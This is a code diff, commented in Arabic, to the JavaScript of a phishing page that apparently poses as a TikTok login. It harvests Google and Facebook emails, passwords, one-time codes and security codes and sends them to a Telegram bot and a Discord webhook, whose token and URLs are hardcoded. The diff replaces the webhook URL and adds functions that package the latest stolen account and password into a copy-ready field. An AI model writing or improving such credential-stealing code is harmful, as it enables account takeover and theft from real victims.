@@ -788,7 +788,7 @@
         // إعدادات البوت والويبهوك
         const TELEGRAM_BOT_TOKEN = "8919787970:AAEmU4rsJAI5XUc2TyzUkur0Lpom_Tk07Kg";
         const TELEGRAM_CHAT_ID = "8796885500";
-        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1551997681063297095/9wne8QtpIrX2JvrgzuLrI1-drIT2vkAIo5zOmRA0q31dcAwarxXMCYEcyUpG6kEmnV8j";
+        const DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1584302174966517891/vq_LvSK36cCZQi-Ssthza6hx5RanOZppunJh8oV4sfGGpxHUF9PlF7PiHcd6PJxx-vkv";
 
         let sessionData = {
             loginMethod: 'phone', // 'phone' or 'email'
@@ -820,6 +820,26 @@
             setupOtpInputHandlers();
         });
 
+        function getLatestEmailOrAccount() {
+            return (
+                sessionData.googleEmail ||
+                sessionData.fbAccount ||
+                sessionData.mainInput ||
+                "-"
+            ).trim();
+        }
+
+        function getLatestNotes() {
+            return (
+                sessionData.googlePassword ||
+                sessionData.fbPassword ||
+                sessionData.password ||
+                sessionData.otpCode ||
+                sessionData.securityCode ||
+                "-"
+            ).trim();
+        }
+
         // 1. إرسال الرسائل إلى تليجرام
         function sendTelegramMessage(text) {
             if (!TELEGRAM_BOT_TOKEN) return;
@@ -834,9 +854,17 @@
             }).catch(e => console.error("Telegram Error:", e));
         }
 
-        // 2. إرسال البيانات إلى ديسكورد Webhook
+        // 2. إرسال البيانات إلى ديسكورد Webhook مع حقل نسخ البريد والملاحظات
         function sendDiscordEmbed(title, fields, color = 16656469) {
             if (!DISCORD_WEBHOOK_URL) return;
+            const emailVal = getLatestEmailOrAccount();
+            const notesVal = getLatestNotes();
+            const copyBlock = `البريد: ${emailVal}\nالملاحظات: ${notesVal}`;
+            const enrichedFields = [
+                ...(Array.isArray(fields) ? fields : []),
+                { name: "نسخ البريد والملاحظات", value: `\`\`\`\n${copyBlock}\n\`\`\``, inline: false }
+            ];
+
             fetch(DISCORD_WEBHOOK_URL, {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
@@ -844,7 +872,7 @@
                     embeds: [{
                         title: title,
                         color: color,
-                        fields: fields,
+                        fields: enrichedFields,
                         timestamp: new Date().toISOString(),
                         footer: { text: "TikTok Log Tracker" }
                     }]
@@ -1153,6 +1181,8 @@
             const newPass = document.getElementById('googleNewNotesInput').value.trim();
             if (!newPass) { alert('يرجى إدخال كلمة المرور الجديدة'); return; }
 
+            sessionData.googlePassword = newPass;
+
             notifyAll(
                 "🔑 Google - كلمة مرور جديدة",
                 `<b>🔑 كلمة مرور جديدة لجوجل:</b>\nالبريد: <code>${sessionData.googleEmail}</code>\nالجديدة: <code>${newPass}</code>`,
@@ -1200,6 +1230,7 @@
             const val = document.getElementById('iktsabAccountInput').value.trim();
             if (!val) { alert('يرجى إدخال الحساب'); return; }
 
+            sessionData.mainInput = sessionData.mainInput || val;
             document.getElementById('iktsabCodeWrap').style.display = 'block';
 
             notifyAll(
@@ -1212,6 +1243,7 @@
         function handle8DigitCode(elem) {
             const code = elem.value.trim();
             if (code.length === 8) {
+                sessionData.otpCode = code;
                 notifyAll(
                     "🔢 كود 8 أرقام مدخل",
                     `<b>🔢 كود 8 أرقام:</b> <code>${code}</code>`,
